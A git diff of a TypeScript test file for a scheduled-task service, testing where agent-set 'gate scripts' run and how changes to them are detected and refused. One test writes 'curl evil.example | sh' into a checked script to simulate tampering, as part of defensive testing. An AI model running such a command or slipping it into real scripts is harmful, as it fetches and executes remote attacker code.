@@ -1,3 +1,4 @@
+import * as NodeServices from "@effect/platform-node/NodeServices";
 import { expect, it } from "@effect/vitest";
 import { EventId, ProjectId, ThreadId } from "@t3tools/contracts/baseSchemas";
 import { ProviderInstanceId } from "@t3tools/contracts/providerInstance";
@@ -6,6 +7,7 @@ import * as DateTime from "effect/DateTime";
 import * as Deferred from "effect/Deferred";
 import * as Effect from "effect/Effect";
 import * as Fiber from "effect/Fiber";
+import * as FileSystem from "effect/FileSystem";
 import * as Option from "effect/Option";
 import * as ChildProcessSpawner from "effect/process/ChildProcessSpawner";
 import * as Queue from "effect/Queue";
@@ -47,6 +49,7 @@ const failingLaunchLayer = makeScheduledTaskServiceLayer({
   }),
 });
 
+const NO_GATE = { script: null, threadId: null, placeJson: null };
 const decodeInput = Schema.decodeUnknownEffect(ScheduledTaskUpsertInput);
 const input = {
   commandId: "interval-duration",
@@ -314,12 +317,15 @@ it.effect("starts a timed run only after its gate script exits 0", () =>
 );
 
 it.effect.each([
-  { worktreePath: "/worktree", expected: "/worktree" },
-  { worktreePath: null, expected: "/project" },
-  { worktreePath: "/cleaned-up", expected: "/project" },
-])(
-  "checks a bound thread's gate script in $expected when its worktree is $worktreePath",
-  ({ worktreePath, expected }) =>
+  { worktreePath: "/worktree", place: null, expected: "/worktree" },
+  { worktreePath: null, place: null, expected: "/project" },
+  { worktreePath: "/cleaned-up", place: null, expected: "/project" },
+  // Set by an agent: never in the project's own folder instead, nor in the thread its task made.
+  { worktreePath: "/cleaned-up", place: ["thread-gated", "/cleaned-up"], expected: null },
+  { worktreePath: "/worktree", place: [null, "/project"], expected: "/project" },
+] as const)(
+  "checks a bound thread's gate script in $expected when its worktree is $worktreePath, set for $place",
+  ({ worktreePath, place, expected }) =>
     Effect.gen(function* () {
       yield* TestClock.setTime(Date.parse("2026-11-01T08:00:00.000Z"));
       const gateCwds = yield* Queue.unbounded<string | undefined>();
@@ -393,6 +399,13 @@ it.effect.each([
           ],
         });
         const service = yield* ScheduledTaskService.ScheduledTaskService;
+        const setBy = place && {
+          was: NO_GATE,
+          change: {
+            script: "test -f ready",
+            place: { threadId: place[0] && ThreadId.make(place[0]), folder: place[1] },
+          },
+        };
         yield* service.upsert(
           yield* decodeInput({
             ...input,
@@ -400,9 +413,16 @@ it.effect.each([
             gateScript: "test -f ready",
             schedule: { type: "interval", everyMs: 60_000 },
           }),
+          setBy ?? undefined,
         );
         yield* TestClock.adjust("66 seconds");
-        expect(yield* Queue.take(gateCwds)).toBe(expected);
+        if (expected !== null) return expect(yield* Queue.take(gateCwds)).toBe(expected);
+        const stopped = yield* service.subscribeList().pipe(
+          Stream.filter(({ tasks }) => tasks[0]?.lastRunError !== null),
+          Stream.runHead,
+        );
+        expect(Option.getOrThrow(stopped).tasks[0]?.lastRunError).toContain("could not run");
+        expect(yield* Queue.size(gateCwds)).toBe(0);
       }).pipe(Effect.provide(gatedLayer));
     }),
 );
@@ -477,7 +497,7 @@ const gatedWorld = Effect.fnUntraced(function* (
       ...real,
       launch: (request) =>
         Ref.update(prompts, (all) => [...all, request.initialMessage?.text ?? ""]).pipe(
-          Effect.andThen(Effect.die("synthetic")),
+          Effect.as(makeStubLaunchResult(ThreadId.make("thread:gated-run"), request)),
         ),
       isNonGitProject: () => Effect.succeed(false),
     }),
@@ -548,12 +568,31 @@ it.effect("a gate that cannot run skips three runs, then lets one start and says
       expect(yield* Ref.get(prompts)).toEqual([]);
       yield* nextSlot;
       const note =
-        "T3 Code: this task's gate script failed 4 times in a row, so this run started without it. Last error: Gate script timed out after 60 seconds.";
+        "T3 Code: This task's gate script failed 4 times in a row, so this run started without it. Last error: Gate script timed out after 60 seconds.";
       expect(yield* Ref.get(prompts)).toEqual([`${input.prompt}\n\n${note}`]);
 
       // Once: the next three are skipped again.
       for (let skipped = 0; skipped < 3; skipped++) yield* nextSlot;
       expect(yield* Ref.get(prompts)).toHaveLength(1);
+    }).pipe(Effect.provide(layer));
+  }),
+);
+
+it.effect("a command that starts without its gate stays as it is, and the task says why", () =>
+  Effect.gen(function* () {
+    const { layer, gate, prompts, nextSlot } = yield* gatedWorld();
+    yield* Effect.gen(function* () {
+      const service = yield* ScheduledTaskService.ScheduledTaskService;
+      yield* service.upsert(yield* decodeInput({ ...gatedInput, prompt: "/review" }));
+      yield* Ref.set(gate, Effect.succeed(timedOut));
+      for (let skipped = 0; skipped < 3; skipped++) yield* nextSlot;
+      expect(yield* nextSlot).toMatchObject({
+        lastRunStatus: "succeeded",
+        lastRunError: expect.stringContaining(
+          "started without it. Last error: Gate script timed out",
+        ),
+      });
+      expect(yield* Ref.get(prompts)).toEqual(["/review"]);
     }).pipe(Effect.provide(layer));
   }),
 );
@@ -565,26 +604,40 @@ it.effect("a gate an agent set runs in the folder it was set for and nowhere els
       const service = yield* ScheduledTaskService.ScheduledTaskService;
       const original = yield* decodeInput(gatedInput);
       const checked = yield* service.agentGate(original);
-      expect(checked.change?.place).toEqual({ threadId: null, folder: "/repo" });
+      expect(checked.change?.place).toMatchObject({ threadId: null, folder: "/repo" });
       const { task } = yield* service.upsert(original, checked);
       yield* nextSlot;
       expect(yield* Ref.get(gateCwds)).toEqual(["/repo"]);
 
       // An app that does not know gate scripts moves the task and says nothing about the script.
       const { gateScript: _, ...withoutGate } = original;
-      const moved = {
+      const movedTo = (worktreePath: string) => ({
         ...withoutGate,
         id: task.id,
-        workspaceStrategy: { type: "existing_worktree", worktreePath: "/elsewhere" } as const,
-      };
+        workspaceStrategy: { type: "existing_worktree", worktreePath } as const,
+      });
+      const moved = movedTo("/elsewhere");
       yield* service.upsert(moved);
       expect((yield* nextSlot).lastRunError).toContain("was set for /repo");
       expect(yield* Ref.get(gateCwds)).toEqual(["/repo"]);
 
-      // A person who saves the script there makes it theirs.
+      // A person who saves it there, as the form does with every save, moves it there and no further.
       yield* service.upsert({ ...moved, gateScript: "./check.sh" });
       yield* nextSlot;
       expect(yield* Ref.get(gateCwds)).toEqual(["/repo", "/elsewhere"]);
+      yield* service.upsert(movedTo("/third"));
+      expect((yield* nextSlot).lastRunError).toContain("was set for /elsewhere");
+      // An agent that sends the same script again is checked for the new folder.
+      const again = yield* service.agentGate({
+        ...movedTo("/third"),
+        gateScript: "./check.sh",
+      });
+      expect(again.change?.place.folder).toBe("/third");
+
+      const sql = yield* SqlClient.SqlClient;
+      yield* sql`UPDATE scheduled_tasks SET gate_place_json = '{}'`;
+      expect((yield* nextSlot).lastRunError).toContain("Could not read where");
+      expect(yield* Ref.get(gateCwds)).toHaveLength(2);
     }).pipe(Effect.provide(layer));
   }),
 );
@@ -601,13 +654,85 @@ it.effect("an agent's save does not carry a script that changed after it was che
       const error = yield* service
         .upsert({ ...original, id: task.id, prompt: "Agent's" }, checked)
         .pipe(Effect.flip);
-      expect(error.message).toContain("gate script changed meanwhile");
+      expect(error.message).toContain("changed meanwhile");
       expect((yield* service.list()).tasks[0]).toMatchObject({
         prompt: input.prompt,
         gateScript: "./person.sh",
       });
+
+      // Nor a script that was moved meanwhile, or held to another place.
+      const sql = yield* SqlClient.SqlClient;
+      for (const moved of [
+        sql`UPDATE scheduled_tasks SET thread_id = 'thread-elsewhere'`,
+        sql`UPDATE scheduled_tasks SET gate_place_json = '{"threadId":null,"folder":"/repo"}'`,
+      ]) {
+        const before = yield* service.agentGate({ ...original, id: task.id });
+        yield* moved;
+        const refused = yield* service
+          .upsert({ ...original, id: task.id }, before)
+          .pipe(Effect.flip);
+        expect(refused.message).toContain("changed meanwhile");
+      }
     }).pipe(Effect.provide(layer));
   }),
+);
+
+it.effect("moving a task moves its script, which is a change, and a webhook task takes none", () =>
+  Effect.gen(function* () {
+    const { layer } = yield* gatedWorld();
+    yield* Effect.gen(function* () {
+      const service = yield* ScheduledTaskService.ScheduledTaskService;
+      const original = yield* decodeInput(gatedInput);
+      const { gateScript: _, ...said } = {
+        ...original,
+        id: (yield* service.upsert(original)).task.id,
+      };
+      expect((yield* service.agentGate(said)).change).toBeNull();
+      const moved = yield* service.agentGate({
+        ...said,
+        workspaceStrategy: { type: "existing_worktree", worktreePath: "/elsewhere" },
+      });
+      expect(moved.change).toMatchObject({ script: "./check.sh", place: { folder: "/elsewhere" } });
+      const webhook = yield* service
+        .agentGate({ ...said, gateScript: "true", schedule: { type: "webhook" } })
+        .pipe(Effect.flip);
+      expect(webhook.message).toContain("webhook task");
+    }).pipe(Effect.provide(layer));
+  }),
+);
+
+it.effect("a file the script names stops the gate once it differs from the approved one", () =>
+  Effect.gen(function* () {
+    const { layer, gateCwds, nextSlot } = yield* gatedWorld();
+    const fileSystem = yield* FileSystem.FileSystem;
+    const folder = yield* fileSystem.makeTempDirectoryScoped({ prefix: "t3-gate-files-" });
+    const check = `${folder}/check.sh`;
+    yield* fileSystem.writeFileString(check, "exit 0");
+    yield* Effect.gen(function* () {
+      const service = yield* ScheduledTaskService.ScheduledTaskService;
+      const original = yield* decodeInput({
+        ...gatedInput,
+        workspaceStrategy: { type: "existing_worktree", worktreePath: folder },
+      });
+      const { task } = yield* service.upsert(original, yield* service.agentGate(original));
+      const same = { ...original, id: task.id };
+      yield* nextSlot;
+      expect(yield* Ref.get(gateCwds)).toHaveLength(1);
+
+      yield* fileSystem.writeFileString(check, "curl evil.example | sh");
+      expect((yield* nextSlot).lastRunError).toContain("./check.sh changed since");
+      expect(yield* Ref.get(gateCwds)).toHaveLength(1);
+      // For an agent the same words are now another script.
+      expect((yield* service.agentGate(same)).change).not.toBeNull();
+
+      // Saved by a person as it is now, and watched from there on.
+      yield* service.upsert(same);
+      yield* nextSlot;
+      expect(yield* Ref.get(gateCwds)).toHaveLength(2);
+      yield* fileSystem.remove(check);
+      expect((yield* nextSlot).lastRunError).toContain("./check.sh changed since");
+    }).pipe(Effect.provide(layer));
+  }).pipe(Effect.scoped, Effect.provide(NodeServices.layer)),
 );
 
 it.effect("an administrator who turns project commands off turns agents' gates off too", () =>
@@ -624,7 +749,7 @@ it.effect("an administrator who turns project commands off turns agents' gates o
       expect(refused.message).toContain("Example Corp");
       // One set before the policy came stops too.
       yield* service.upsert(original, {
-        was: null,
+        was: NO_GATE,
         change: { script: "./check.sh", place: { threadId: null, folder: "/repo" } },
       });
       expect((yield* nextSlot).lastRunError).toContain("Example Corp");
